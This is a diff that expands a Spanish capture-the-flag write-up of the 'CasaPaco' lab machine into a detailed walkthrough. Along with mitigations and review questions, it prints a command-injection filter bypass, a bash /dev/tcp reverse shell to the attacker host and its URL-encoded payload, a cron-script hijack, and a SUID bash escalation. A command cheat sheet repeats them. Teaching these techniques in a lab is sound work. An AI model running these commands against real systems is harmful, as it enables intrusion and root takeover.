@@ -1,4 +1,365 @@
-<!doctype html><html lang="es"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><title>CasaPaco | FrankyHE</title><link rel="stylesheet" href="../assets/style.css?v=5"></head><body><header class="topbar"><a class="brand" href="../">&lt;Franky<span>HE</span>/&gt;</a><a href="catalogo.html?nivel=easy">← Pan comido</a></header><main class="article"><a class="back" href="catalogo.html?nivel=easy">← Volver a Pan comido</a><p class="eyebrow">THE HACKERS LABS · DEBIAN · PAN COMIDO</p><h1>CasaPaco — Command Injection, CRON y SUID</h1><p>Laboratorio autorizado de seguridad ofensiva. Este informe documenta la superficie expuesta, los hallazgos y el impacto confirmado.</p><h2>1. Reconocimiento</h2><p>SSH y Apache.</p><p>La enumeración permite priorizar servicios según la información que exponen y comprobar hipótesis antes de atribuirles vulnerabilidades.</p><h2>2. Acceso inicial</h2><p>Un formulario de pedidos utilizaba shell_exec con filtros insuficientes. Un endpoint alternativo carecía de validación.</p><p>La inyección de comandos aparece cuando una entrada no confiable alcanza un intérprete de shell. Los filtros parciales y rutas alternativas pueden dejar controles inconsistentes.</p><h2>3. Enumeración interna</h2><p>Se obtuvo acceso como www-data y se identificó un script modificable por usuarios no privilegiados ejecutado periódicamente por root.</p><p>La seguridad de CRON depende también de los permisos de los scripts y sus directorios, no solo de quién figura como propietario de la tarea.</p><h2>4. Privilegios e impacto</h2><p>Se confirmó EUID 0 y recuperación de ambas flags mediante el mecanismo SUID.</p><p>El UID efectivo determina numerosos controles de acceso del proceso. La comprobación de EUID 0 acredita el impacto privilegiado.</p><h2>5. Validación técnica</h2><p>Comandos de referencia para comprobar identidad, grupos y permisos locales en un laboratorio Linux. No representan una transcripción de la sesión original.</p><pre><code>id
-whoami
-groups
-sudo -l</code></pre><h2>6. Mitigaciones</h2><p>Eliminar ejecución de entradas arbitrarias, retirar endpoints obsoletos y proteger scripts CRON.</p><p>Desde una perspectiva defensiva, conviene verificar las correcciones mediante una nueva revisión de permisos, configuración y registros de autenticación y ejecución.</p><h2>Conclusión</h2><p>Command Injection, CRON y SUID: el análisis relaciona la exposición inicial con los permisos efectivos y el alcance del compromiso. Se omiten contraseñas y valores de flags; las limitaciones de evidencia se indican en cada fase.</p><p><strong>Autor:</strong> FrankyHE · Laboratorio autorizado.</p></main><footer><strong>&lt;Franky<span>HE</span>/&gt;</strong><p>Hacking ético y aprendizaje práctico · FrankyHE</p></footer><script src="../assets/app.js"></script></body></html>
+<!doctype html><html lang="es"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><meta name="description" content="Writeup ampliado de CasaPaco en The Hackers Labs: reconocimiento, explotación, escalada, análisis y mitigaciones."><title>CasaPaco | FrankyHE</title><link rel="stylesheet" href="../assets/style.css?v=5"></head><body><header class="topbar"><a class="brand" href="../">&lt;Franky<span>HE</span>/&gt;</a><a href="catalogo.html?nivel=easy">← Pan comido</a></header><main class="article"><a class="back" href="catalogo.html?nivel=easy">← Volver a Pan comido</a><p class="eyebrow">THE HACKERS LABS · WRITEUP AMPLIADO · PAN COMIDO</p><h1>CasaPaco — Resolución explicada</h1><p>Documentación ampliada a partir del informe de laboratorio original. Los comandos, las observaciones y las explicaciones se presentan con fines formativos en un entorno autorizado. Las credenciales y los valores de las flags se han omitido deliberadamente.</p><h2>CasaPaco — Informe de repaso</h2>
+<blockquote>[!success] Resultado  </blockquote>
+<blockquote>Máquina <strong>CasaPaco</strong> (TheHackersLabs) completada. Acceso inicial como <code>www-data</code>, ejecución privilegiada mediante cron y shell con <strong>EUID 0</strong>. Recuperadas las flags de <code>pacogerente</code> y <code>root</code>. Los valores de las flags no se reproducen porque no quedaron compartidos en la conversación.</blockquote>
+<blockquote>[!info] Objetivo de estas notas  </blockquote>
+<blockquote>Comprender <strong>por qué</strong> funcionó cada paso y poder reconocer las mismas debilidades en futuros laboratorios. Solo se documentan como pasos principales los hallazgos y técnicas que resultaron útiles; se comentan algunas pruebas fallidas cuando explican un concepto esencial.</blockquote>
+<h3>1. Entorno del laboratorio</h3>
+<table><tr><th>Elemento</th><th>Valor</th></tr><tr><td>Máquina atacante</td><td>Parrot Linux</td></tr><tr><td>IP atacante</td><td><code>192.168.0.34</code></td></tr><tr><td>Máquina objetivo</td><td><code>192.168.0.39</code></td></tr><tr><td>Nombre configurado</td><td><code>casapaco.thl</code></td></tr><tr><td>Servicios abiertos</td><td>SSH <code>22/tcp</code>, HTTP <code>80/tcp</code></td></tr><tr><td>Servidor web</td><td>Apache 2.4.62 (Debian)</td></tr><tr><td>SSH</td><td>OpenSSH 9.2p1 Debian</td></tr><tr><td>Usuario de acceso inicial</td><td><code>www-data</code> (UID 33)</td></tr><tr><td>Usuario local identificado</td><td><code>pacogerente</code> (UID 1001)</td></tr><tr><td>Objetivo final</td><td>Root</td></tr></table>
+<h3>Flujo del ataque</h3>
+<pre><code>Reconocimiento de red
+        ↓
+HTTP: Casa Paco - Para Llevar
+        ↓
+POST /llevar.php — ejecución de comandos
+        ↓
+Lectura de código y comprensión de filtros
+        ↓
+Evasión con sustitución vacía $()
+        ↓
+Lectura de llevar1.php — endpoint sin filtros
+        ↓
+Reverse shell → www-data
+        ↓
+TTY mediante script
+        ↓
+Enumeración de /home/pacogerente
+        ↓
+fabada.sh modificable + cron ejecutado por root
+        ↓
+Comprobación de ejecución como root
+        ↓
+Copia SUID de Bash → bash -p → EUID 0
+        ↓
+Flags user.txt y root.txt</code></pre>
+<h3>2. Reconocimiento de la red</h3>
+<p>Primero identificamos la IP de la máquina del laboratorio en la red local:</p>
+<pre><code>sudo arp-scan -I ens33 --localnet --ignoredups</code></pre>
+<ul>
+<li><code>-I ens33</code>: selecciona la interfaz de red.</li>
+<li><code>--localnet</code>: examina la subred local de esa interfaz.</li>
+<li><code>--ignoredups</code>: evita mostrar respuestas ARP duplicadas.</li>
+</ul>
+<p>El objetivo identificado fue <code>192.168.0.39</code> (MAC observada <code>00:0c:29:23:6b:35</code>).</p>
+<h3>Escaneo de todos los puertos TCP</h3>
+<pre><code>sudo nmap -p- --open -sS --min-rate 5000 -vvv -n -Pn 192.168.0.39 -oG allPorts</code></pre>
+<table><tr><th>Opción</th><th>Función</th></tr><tr><td><code>-p-</code></td><td>Escanea los 65.535 puertos TCP</td></tr><tr><td><code>--open</code></td><td>Muestra los puertos abiertos</td></tr><tr><td><code>-sS</code></td><td>Escaneo SYN</td></tr><tr><td><code>--min-rate 5000</code></td><td>Solicita una tasa mínima de envío de paquetes; puede sacrificar fiabilidad en otras redes</td></tr><tr><td><code>-vvv</code></td><td>Aumenta la verbosidad</td></tr><tr><td><code>-n</code></td><td>No realiza resolución DNS</td></tr><tr><td><code>-Pn</code></td><td>Omite el descubrimiento previo por ping</td></tr><tr><td><code>-oG allPorts</code></td><td>Guarda el resultado en formato grepable</td></tr></table>
+<p><strong>Resultado:</strong> <code>22/tcp</code> y <code>80/tcp</code>.</p>
+<h3>Enumeración de servicios</h3>
+<pre><code>nmap -sCV -p22,80 192.168.0.39 -oN targeted</code></pre>
+<ul>
+<li><code>-sC</code>: ejecuta scripts NSE predeterminados.</li>
+<li><code>-sV</code>: detecta versiones de servicios.</li>
+<li><code>-oN</code>: guarda el resultado legible.</li>
+</ul>
+<p>HTTP redirigía al nombre <code>casapaco.thl</code>, que configuramos para resolver hacia el objetivo. La página ofrecía un formulario de pedidos.</p>
+<h3>3. Identificación del punto de entrada web</h3>
+<p>La página <strong>Casa Paco - Para Llevar</strong> contenía un formulario parecido a este:</p>
+<pre><code>&lt;form action=&quot;llevar.php&quot; method=&quot;POST&quot; class=&quot;order-form&quot;&gt;
+  &lt;input type=&quot;text&quot; name=&quot;name&quot; required&gt;
+  &lt;input type=&quot;text&quot; name=&quot;dish&quot; required&gt;
+  &lt;button type=&quot;submit&quot;&gt;Enviar Pedido&lt;/button&gt;
+&lt;/form&gt;</code></pre>
+<p>El parámetro relevante era <strong><code>dish</code></strong>: el nombre del plato enviado mediante POST a <code>llevar.php</code>.</p>
+<h3>Comprobación de ejecución de comandos</h3>
+<p>Al probar <code>id</code> como valor de <code>dish</code>, la respuesta incluyó:</p>
+<pre><code>uid=33(www-data) gid=33(www-data) groups=33(www-data)</code></pre>
+<p>Y al enviar:</p>
+<pre><code>echo PRUEBA123</code></pre>
+<p>la aplicación devolvió:</p>
+<pre><code>PRUEBA123</code></pre>
+<p><strong>Conclusión:</strong> el valor controlado por el usuario se estaba ejecutando como comando del sistema operativo. No hacía falta anteponer <code>callos|</code> ni utilizar un separador para conseguir ejecución.</p>
+<blockquote>[!important] Concepto: OS Command Injection (CWE-78)  </blockquote>
+<blockquote>Se produce cuando una aplicación introduce datos no confiables en una orden del sistema operativo. Si el intérprete de comandos procesa esos datos, el atacante puede alterar o sustituir la operación prevista. La identidad y los permisos del proceso web determinan el alcance inicial.</blockquote>
+<h3>4. Evasión de filtros de <code>llevar.php</code></h3>
+<p>En la investigación aparecieron respuestas de error para palabras como <code>whoami</code>, <code>ls</code> y <code>cat</code>, así como para determinados caracteres especiales. La prueba decisiva fue utilizar una <strong>sustitución de comandos vacía</strong>.</p>
+<h3>La sintaxis <code>$()</code></h3>
+<p>En una shell POSIX, <code>$(comando)</code> ejecuta un comando y sustituye la expresión por su salida estándar. Por ejemplo:</p>
+<pre><code>echo $(id)</code></pre>
+<p>produjo la información del usuario <code>www-data</code>.</p>
+<p>Una sustitución vacía, <code>$()</code>, no aporta texto al nombre del comando. Eso permite interrumpir una palabra en la petición y reconstruirla cuando la shell interpreta la entrada:</p>
+<pre><code>w$()hoami
+l$()s
+c$()at</code></pre>
+<p>Así, se logró ejecutar:</p>
+<pre><code>echo $(w$()hoami)</code></pre>
+<p>que devolvió el nombre del usuario web, y:</p>
+<pre><code>l$()s</code></pre>
+<p>que listó:</p>
+<pre><code>index.html
+llevar.php
+llevar1.php
+menu.html
+pedidos.log
+static</code></pre>
+<blockquote>[!tip] ¿Por qué funcionó?  </blockquote>
+<blockquote>La aplicación analizaba el <strong>texto original</strong> de la petición. La palabra <code>ls</code> no aparecía de forma consecutiva en <code>l$()s</code>. Después del filtro, la shell procesaba <code>$()</code> y ejecutaba el nombre reconstruido. El problema es confiar en una lista negra textual para controlar un intérprete de comandos.</blockquote>
+<h3>Lectura del código fuente</h3>
+<p>La evasión permitió ejecutar:</p>
+<pre><code>c$()at llevar.php</code></pre>
+<p>El código relevante era:</p>
+<pre><code>$dish = $_POST[&quot;dish&quot;];
+
+$pattern_blacklist = '/\b(whoami|ls|pwd|cat|sh|bash)\b/i';
+if (preg_match($pattern_blacklist, $dish)) {
+    die('Error: Pide comida no intentes hackearme. Los callos estan muy ricos.');
+}
+
+$allowed_pattern = '/^[a-zA-Z0-9\s\$\(\)\-\_\.\|]*$/';
+if (!preg_match($allowed_pattern, $dish)) {
+    die('Error: Pide comida no intentes hackearme. Los callos estan muy ricos.');
+}
+
+$output = shell_exec(&quot;$dish&quot;);</code></pre>
+<p><strong>Primer filtro:</strong> una expresión regular que detectaba determinadas palabras completas, ignorando mayúsculas y minúsculas (<code>/i</code>).</p>
+<p><strong>Segundo filtro:</strong> una lista de caracteres admitidos: letras, números, espacios, <code>$</code>, paréntesis, guiones, guion bajo, punto y tubería. Rechazaba, entre otros, comillas, <code>/</code>, <code>\</code>, <code>*</code>, <code>;</code>, <code>&amp;</code>, <code>&lt;</code>, <code>&gt;</code> y llaves.</p>
+<p><strong>Vulnerabilidad real:</strong></p>
+<pre><code>$output = shell_exec(&quot;$dish&quot;);</code></pre>
+<p><code>preg_match()</code> no convierte una ejecución arbitraria en segura: la shell sigue interpretando estructuras permitidas por el filtro.</p>
+<h3>Lo que aprendimos de los intentos con Base64</h3>
+<p>Intentamos reconstruir <code>whoami</code> mediante Base64 (<code>d2hvYW1p</code>). La cadena literal se podía imprimir, pero las combinaciones con decodificación no dieron un resultado útil. <strong>No se demostró que <code>base64</code> estuviese prohibido individualmente</strong>; algunos intentos mezclaban varias construcciones y la salida de error podía quedar oculta. La lectura del PHP resultó mucho más esclarecedora que seguir probando payloads a ciegas.</p>
+<h3>5. Descubrimiento del segundo endpoint vulnerable</h3>
+<p>La enumeración mostró <code>llevar1.php</code>. Lo leímos con:</p>
+<pre><code>c$()at llevar1.php</code></pre>
+<p>Su código relevante era:</p>
+<pre><code>if ($_SERVER[&quot;REQUEST_METHOD&quot;] === &quot;POST&quot;) {
+    $name = htmlspecialchars($_POST[&quot;name&quot;]);
+    $dish = $_POST[&quot;dish&quot;];
+    $output = shell_exec(&quot;$dish&quot;);
+}</code></pre>
+<p>A diferencia de <code>llevar.php</code>, <strong>no aplicaba los filtros anteriores</strong>. Se confirmó que era accesible por HTTP enviando una petición POST con <code>dish=whoami</code>, que devolvió <code>www-data</code>.</p>
+<blockquote>[!warning] Lección  </blockquote>
+<blockquote>Un endpoint alternativo o una versión antigua accesible puede anular las restricciones del endpoint principal. La seguridad debe aplicarse de forma consistente y, sobre todo, no depender de ejecutar entradas arbitrarias en una shell.</blockquote>
+<h3>6. Reverse shell como <code>www-data</code></h3>
+<p>Una vez comprobado <code>/llevar1.php</code>, preparamos un listener en Parrot:</p>
+<pre><code>nc -lvnp 4444</code></pre>
+<table><tr><th>Parámetro</th><th>Significado</th></tr><tr><td><code>-l</code></td><td>Escuchar conexiones</td></tr><tr><td><code>-v</code></td><td>Mostrar detalles</td></tr><tr><td><code>-n</code></td><td>Evitar resolución DNS</td></tr><tr><td><code>-p 4444</code></td><td>Puerto de escucha</td></tr></table>
+<p>El comando de reverse shell enviado a través de <code>dish</code> fue:</p>
+<pre><code>bash -c 'bash -i &gt;&amp; /dev/tcp/192.168.0.34/4444 0&gt;&amp;1'</code></pre>
+<h3>Desglose del comando</h3>
+<ul>
+<li><code>bash -c '...'</code>: ejecuta una cadena con Bash.</li>
+<li><code>bash -i</code>: abre una Bash interactiva.</li>
+<li><code>/dev/tcp/IP/PUERTO</code>: funcionalidad de Bash para abrir una conexión TCP mediante redirecciones.</li>
+<li><code>&gt;&amp;</code>: redirige descriptores de salida hacia la conexión.</li>
+<li><code>0&gt;&amp;1</code>: conecta también la entrada estándar al canal redirigido.</li>
+</ul>
+<h3>El detalle decisivo: codificación del formulario</h3>
+<p>La primera petición se cortaba en <code>&gt;&amp;</code> porque, en <code>application/x-www-form-urlencoded</code>, <strong><code>&amp;</code> separa parámetros</strong>. La aplicación recibía solo la primera parte del comando.</p>
+<p>Se resolvió enviando el valor correctamente codificado en el cuerpo de la petición:</p>
+<pre><code>name=Fran&amp;dish=bash+-c+%27bash+-i+%3E%26+%2Fdev%2Ftcp%2F192.168.0.34%2F4444+0%3E%261%27</code></pre>
+<table><tr><th>Carácter</th><th>Forma codificada</th></tr><tr><td>Espacio</td><td><code>+</code></td></tr><tr><td><code>'</code></td><td><code>%27</code></td></tr><tr><td><code>&gt;</code></td><td><code>%3E</code></td></tr><tr><td><code>&amp;</code></td><td><code>%26</code></td></tr><tr><td><code>/</code></td><td><code>%2F</code></td></tr></table>
+<p>Se recibió la conexión en el listener. La shell inicial tenía el usuario <code>www-data</code> y el directorio de trabajo <code>/var/www/html</code>.</p>
+<blockquote>[!tip] Diferencia entre dos capas  </blockquote>
+<blockquote>Un payload puede ser válido para Bash y, aun así, llegar truncado a PHP por la codificación HTTP. Primero se interpreta el formulario; después el código PHP; finalmente, la shell del sistema.</blockquote>
+<h3>7. Estabilización de la terminal sin Python</h3>
+<p>La sesión inicial mostraba:</p>
+<pre><code>bash: cannot set terminal process group: Inappropriate ioctl for device
+bash: no job control in this shell</code></pre>
+<p>No permitía borrar correctamente ni gestionar trabajos interactivos. Probamos <code>python3</code>, pero el sistema respondió:</p>
+<pre><code>bash: python3: command not found</code></pre>
+<h3>Solución efectiva: <code>script</code></h3>
+<p>Comprobamos la herramienta:</p>
+<pre><code>which script
+# /usr/bin/script</code></pre>
+<p>Y generamos una pseudoterminal:</p>
+<pre><code>script -qc /bin/bash /dev/null</code></pre>
+<p>Verificación:</p>
+<pre><code>tty
+# /dev/pts/0</code></pre>
+<p><strong>¿Qué aporta <code>script</code>?</strong> Crea una pseudoterminal (PTY) asociada al proceso Bash. Eso permite que aplicaciones interactivas reconozcan un terminal.</p>
+<p>Para terminar de recuperar el comportamiento del teclado:</p>
+<ul>
+<li>En la sesión remota, pulsar <strong>Ctrl+Z</strong> para suspender el proceso Netcat local.</li>
+</ul>
+<ul>
+<li><strong>En Parrot</strong>, ejecutar:</li>
+</ul>
+<pre><code>    stty raw -echo; fg</code></pre>
+<ul>
+<li>Volver a la shell remota y configurar:</li>
+</ul>
+<pre><code>    export TERM=xterm
+    reset
+    stty rows 40 columns 120</code></pre>
+<blockquote>[!important] Error que conviene recordar  </blockquote>
+<blockquote><code>stty raw -echo; fg</code> se ejecuta en <strong>Parrot</strong>, después de suspender Netcat. Ejecutarlo dentro de la víctima provoca errores de control de trabajos. Además, hay que definir <code>TERM=xterm</code> antes de usar <code>reset</code> si la terminal aparece como <code>unknown</code>.</blockquote>
+<p>La sesión quedó operativa con Backspace y flechas.</p>
+<h3>8. Enumeración local</h3>
+<p>Confirmamos la identidad:</p>
+<pre><code>whoami
+id
+pwd</code></pre>
+<pre><code>uid=33(www-data) gid=33(www-data) groups=33(www-data)
+/var/www/html</code></pre>
+<p><code>sudo -l</code> pidió una terminal y contraseña; no se obtuvo una vía de sudo.</p>
+<h3>Usuarios con Bash</h3>
+<pre><code>cat /etc/passwd | grep /bin/bash</code></pre>
+<pre><code>root:x:0:0:root:/root:/bin/bash
+pacogerente:x:1001:1001::/home/pacogerente:/bin/bash</code></pre>
+<p><code>/etc/passwd</code> permite identificar cuentas y sus shells configuradas. No implica que sus contraseñas estén disponibles.</p>
+<h3>Directorio de <code>pacogerente</code></h3>
+<pre><code>ls -la /home/pacogerente</code></pre>
+<p>Hallazgos relevantes:</p>
+<pre><code>-rwxrw-rw- 1 pacogerente pacogerente ... fabada.sh
+-rw-r--r-- 1 root        root        ... log.txt
+-rw-r--r-- 1 pacogerente pacogerente ... user.txt</code></pre>
+<ul>
+<li><code>user.txt</code> era legible por todos los usuarios: <strong>podíamos recuperar la flag de usuario desde <code>www-data</code></strong>.</li>
+<li><code>log.txt</code> pertenecía a <code>root</code> y podía leerse.</li>
+<li><code>fabada.sh</code> tenía permisos <code>0766</code> (<code>-rwxrw-rw-</code>): el propietario podía ejecutarlo, y el grupo y otros usuarios podían leerlo y <strong>escribirlo</strong>.</li>
+</ul>
+<blockquote>[!warning] Interpretación de permisos  </blockquote>
+<blockquote>En <code>-rwxrw-rw-</code>, los últimos tres caracteres <code>rw-</code> corresponden a <strong>otros usuarios</strong>. Aunque <code>www-data</code> no sea el propietario, puede modificar el contenido del archivo. Que no tenga <code>x</code> no impide que un usuario privilegiado lo ejecute posteriormente.</blockquote>
+<h3>9. Identificación de la tarea cron vulnerable</h3>
+<p>Leímos el script:</p>
+<pre><code>cat /home/pacogerente/fabada.sh</code></pre>
+<p>Contenido original:</p>
+<pre><code>#!/bin/bash
+# Generar un log de actividad
+echo &quot;Ejecutado por cron el: $(date)&quot; &gt;&gt; /home/pacogerente/log.txt</code></pre>
+<p>El comentario mencionaba cron, pero necesitábamos comprobarlo.</p>
+<h3>Cron del sistema</h3>
+<pre><code>cat /etc/crontab</code></pre>
+<p>No había una entrada explícita para <code>fabada.sh</code>. Eso <strong>no descartaba cron</strong>, porque también existen <code>/etc/cron.d/</code> y crontabs individuales.</p>
+<p>Buscamos la referencia:</p>
+<pre><code>grep -R &quot;fabada.sh&quot; /etc/cron* 2&gt;/dev/null</code></pre>
+<p><strong>Resultado decisivo:</strong></p>
+<pre><code>/etc/cron.d/vuln_cron:* * * * * root /home/pacogerente/fabada.sh</code></pre>
+<h3>Interpretación</h3>
+<pre><code>* * * * * root /home/pacogerente/fabada.sh
+│ │ │ │ │ │
+│ │ │ │ │ └─ Script ejecutado
+│ │ │ │ └─── Usuario de ejecución: root
+│ │ │ └───── Día de la semana: cualquiera
+│ │ └─────── Mes: cualquiera
+│ └───────── Día del mes: cualquiera
+└─────────── Minuto: cualquiera</code></pre>
+<p><strong>Cron ejecutaba el script cada minuto como <code>root</code>.</strong> La combinación de <strong>script modificable por <code>www-data</code> + ejecución programada como root</strong> era la vía de escalada.</p>
+<h3>10. Validación controlada de ejecución como root</h3>
+<p>Añadimos una comprobación al script:</p>
+<pre><code>echo 'id &gt; /home/pacogerente/prueba_root.txt' &gt;&gt; /home/pacogerente/fabada.sh</code></pre>
+<p>Esperamos la ejecución de cron y leímos:</p>
+<pre><code>cat /home/pacogerente/prueba_root.txt</code></pre>
+<p>Se confirmó la ejecución privilegiada; la salida esperada y observada en esta comprobación fue equivalente a:</p>
+<pre><code>uid=0(root) gid=0(root) groups=0(root)</code></pre>
+<h3>¿Por qué elegimos <code>/home/pacogerente</code>?</h3>
+<p>El directorio tenía permisos:</p>
+<pre><code>drwxr-xr-x 3 pacogerente pacogerente ... /home/pacogerente</code></pre>
+<p><code>www-data</code> no podía crear archivos directamente allí, mientras que <code>root</code> sí. Por tanto, la creación de un archivo nuevo con la salida de <code>id</code> era una prueba útil de ejecución privilegiada.</p>
+<blockquote>[!note] La prueba anterior con <code>/tmp</code>  </blockquote>
+<blockquote>Se había añadido <code>id &gt; /tmp/cron_prueba.txt</code> y el archivo no apareció, pese a que <code>log.txt</code> mostraba entradas cada minuto. El motivo <strong>no quedó demostrado</strong>. No debe afirmarse que fuese una protección concreta del sistema. La prueba posterior en el directorio personal sí confirmó la ejecución como root.</blockquote>
+<h3>11. Obtener una shell privilegiada con Bash SUID</h3>
+<p>Una vez demostrada la ejecución como root, aprovechamos la tarea cron para copiar Bash y asignarle el bit SUID:</p>
+<pre><code>echo 'cp /bin/bash /home/pacogerente/bashroot &amp;&amp; chmod 4755 /home/pacogerente/bashroot' &gt;&gt; /home/pacogerente/fabada.sh</code></pre>
+<p>Después de que cron ejecutara la instrucción, verificamos la copia:</p>
+<pre><code>ls -l /home/pacogerente/bashroot</code></pre>
+<p>Permisos esperados:</p>
+<pre><code>-rwsr-xr-x 1 root root ... /home/pacogerente/bashroot</code></pre>
+<h3>¿Qué significa <code>chmod 4755</code>?</h3>
+<ul>
+<li><code>4</code>: activa el bit <strong>SUID</strong>.</li>
+<li><code>7</code>: el propietario puede leer, escribir y ejecutar.</li>
+<li><code>5</code>: grupo puede leer y ejecutar.</li>
+<li><code>5</code>: otros usuarios pueden leer y ejecutar.</li>
+</ul>
+<p>Cuando un ejecutable SUID pertenece a <code>root</code>, puede iniciarse con <strong>UID efectivo de root</strong>, aunque lo lance otro usuario.</p>
+<p>Abrimos la shell:</p>
+<pre><code>/home/pacogerente/bashroot -p</code></pre>
+<p>La opción <code>-p</code> indica a Bash que preserve los privilegios efectivos en lugar de descartarlos. Confirmamos con:</p>
+<pre><code>id</code></pre>
+<p>La comprobación clave es <strong><code>euid=0(root)</code></strong>. El UID real puede continuar siendo el del usuario que inició el proceso; eso no invalida que la shell tenga privilegios efectivos de root.</p>
+<blockquote>[!important] UID real frente a UID efectivo  </blockquote>
+<blockquote><code>uid</code> identifica al usuario real del proceso; <code>euid</code> se usa para muchas comprobaciones de permisos del kernel. Una Bash SUID ejecutada con <code>-p</code> puede mostrar <code>uid=33(www-data)</code> y <code>euid=0(root)</code>.</blockquote>
+<h3>12. Flags y finalización</h3>
+<p><strong>Flag de usuario:</strong></p>
+<pre><code>cat /home/pacogerente/user.txt</code></pre>
+<p><strong>Flag de root:</strong></p>
+<pre><code>cat /root/root.txt</code></pre>
+<p>Ambas se recuperaron durante la resolución. No se incluyen sus valores porque no constan en el historial disponible.</p>
+<h3>Limpieza recomendada del laboratorio</h3>
+<p>La escalada dejó modificaciones en <code>fabada.sh</code> y una copia de Bash con SUID. Antes de cerrar el entorno, conviene:</p>
+<ul>
+<li>Eliminar únicamente las líneas añadidas durante las pruebas, conservando el contenido original de <code>fabada.sh</code>.</li>
+<li>Eliminar <code>/home/pacogerente/bashroot</code> y los archivos de prueba creados por nosotros.</li>
+<li>Verificar que la tarea cron conserva su comportamiento original.</li>
+</ul>
+<p>Estas acciones de limpieza son <strong>recomendaciones</strong>, no pasos cuya ejecución haya quedado confirmada en la conversación.</p>
+<h3>13. Vulnerabilidades identificadas</h3>
+<table><tr><th>Hallazgo</th><th>Evidencia</th><th>Impacto</th></tr><tr><td>Inyección de comandos (CWE-78)</td><td><code>shell_exec(&quot;$dish&quot;)</code></td><td>Ejecución remota como <code>www-data</code></td></tr><tr><td>Filtro evadible por sustitución de shell</td><td><code>l$()s</code>, <code>c$()at</code></td><td>Bypass de la lista negra de <code>llevar.php</code></td></tr><tr><td>Endpoint alternativo sin validación</td><td><code>/llevar1.php</code></td><td>Ejecución de comandos sin las restricciones de la ruta principal</td></tr><tr><td>Script modificable por cualquier usuario</td><td><code>fabada.sh</code> con permisos <code>0766</code></td><td>Posibilidad de alterar una tarea privilegiada</td></tr><tr><td>Cron ejecutado como root</td><td><code>/etc/cron.d/vuln_cron</code></td><td>Escalada de privilegios mediante ejecución programada</td></tr></table>
+<h3>Mitigaciones que conviene conocer</h3>
+<ul>
+<li><strong>No</strong> pasar entradas del usuario a <code>shell_exec()</code> o funciones equivalentes cuando pueda utilizarse una API específica.</li>
+<li>Si es imprescindible ejecutar un programa externo, utilizar argumentos estructurados, validación estricta del dominio de entrada y evitar invocar una shell.</li>
+<li>Retirar versiones antiguas o endpoints de prueba accesibles.</li>
+<li>Aplicar el principio de mínimo privilegio a los procesos web y tareas programadas.</li>
+<li>Impedir que usuarios sin privilegios modifiquen scripts ejecutados por <code>root</code>.</li>
+<li>Auditar periódicamente permisos, propietarios y tareas cron.</li>
+</ul>
+<h3>14. Repaso activo: preguntas para ti</h3>
+<blockquote>[!question] 1. ¿Por qué <code>id</code> fue una prueba mejor que intentar directamente una reverse shell?  </blockquote>
+<blockquote>Porque confirmó ejecución de comandos y reveló el usuario efectivo del proceso web con una acción sencilla y verificable.</blockquote>
+<blockquote>[!question] 2. ¿Por qué <code>l$()s</code> esquivó el filtro?  </blockquote>
+<blockquote>Porque la expresión regular examinaba el texto original y no veía <code>ls</code> consecutivo; la shell reconstruía el nombre después.</blockquote>
+<blockquote>[!question] 3. ¿Por qué el primer payload de reverse shell se truncó?  </blockquote>
+<blockquote>Porque <code>&amp;</code> separa parámetros en <code>application/x-www-form-urlencoded</code> y debía enviarse codificado como <code>%26</code>.</blockquote>
+<blockquote>[!question] 4. ¿Qué diferencia hay entre una reverse shell y una TTY?  </blockquote>
+<blockquote>La reverse shell establece un canal remoto de entrada/salida; la TTY aporta capacidades de terminal interactiva, control de teclado y ejecución de programas que requieren terminal.</blockquote>
+<blockquote>[!question] 5. ¿Por qué <code>script</code> fue importante?  </blockquote>
+<blockquote>Porque Python no estaba disponible y <code>script</code> permitió crear una PTY sin instalar herramientas adicionales.</blockquote>
+<blockquote>[!question] 6. ¿Qué demuestra la línea de <code>/etc/cron.d/vuln_cron</code>?  </blockquote>
+<blockquote>Que la tarea está configurada para ejecutar <code>fabada.sh</code> cada minuto bajo la identidad <code>root</code>.</blockquote>
+<blockquote>[!question] 7. ¿Por qué los permisos <code>0766</code> de <code>fabada.sh</code> eran peligrosos?  </blockquote>
+<blockquote>Porque cualquier usuario podía escribir en un script que luego ejecutaba una tarea privilegiada.</blockquote>
+<blockquote>[!question] 8. ¿Para qué sirve <code>bash -p</code> en la copia SUID?  </blockquote>
+<blockquote>Para preservar el UID efectivo elevado en la shell resultante.</blockquote>
+<blockquote>[!question] 9. ¿Qué deberíamos haber hecho antes con <code>user.txt</code>?  </blockquote>
+<blockquote>Leerlo durante la enumeración inicial: ya tenía permisos de lectura para <code>www-data</code>.</blockquote>
+<h3>15. Chuleta de comandos de CasaPaco</h3>
+<pre><code># Descubrimiento
+sudo arp-scan -I ens33 --localnet --ignoredups
+
+# Puertos y servicios
+sudo nmap -p- --open -sS --min-rate 5000 -vvv -n -Pn 192.168.0.39 -oG allPorts
+nmap -sCV -p22,80 192.168.0.39 -oN targeted
+
+# Bypass de lista negra
+l$()s
+c$()at llevar.php
+c$()at llevar1.php
+
+# Listener
+nc -lvnp 4444
+
+# Reverse shell (endpoint sin filtros)
+bash -c 'bash -i &gt;&amp; /dev/tcp/192.168.0.34/4444 0&gt;&amp;1'
+
+# Pseudoterminal
+script -qc /bin/bash /dev/null
+tty
+
+# Enumeración
+id
+cat /etc/passwd | grep /bin/bash
+ls -la /home/pacogerente
+cat /home/pacogerente/fabada.sh
+grep -R &quot;fabada.sh&quot; /etc/cron* 2&gt;/dev/null
+
+# Validación de ejecución privilegiada
+echo 'id &gt; /home/pacogerente/prueba_root.txt' &gt;&gt; /home/pacogerente/fabada.sh
+cat /home/pacogerente/prueba_root.txt
+
+# Shell SUID
+echo 'cp /bin/bash /home/pacogerente/bashroot &amp;&amp; chmod 4755 /home/pacogerente/bashroot' &gt;&gt; /home/pacogerente/fabada.sh
+/home/pacogerente/bashroot -p
+id
+
+# Flags
+cat /home/pacogerente/user.txt
+cat /root/root.txt</code></pre>
+<hr>
+<h3>16. Conclusión personal de aprendizaje</h3>
+<p>CasaPaco enseña que una explotación exitosa no depende únicamente de conocer payloads: exige <strong>observar las respuestas, formular hipótesis, comprobarlas y revisar el código cuando sea posible</strong>. La solución combinó dos fallos independientes: una aplicación web que ejecutaba comandos recibidos por POST y una tarea cron privilegiada que confiaba en un script escribible por cualquier usuario.</p>
+<p>La secuencia que conviene memorizar es:</p>
+<p><strong>Identificar entrada → confirmar ejecución → entender filtros → ampliar acceso → estabilizar shell → enumerar permisos y tareas → verificar privilegios → escalar → recuperar flags → limpiar.</strong></p>
+<blockquote>[!success] Estado final  </blockquote>
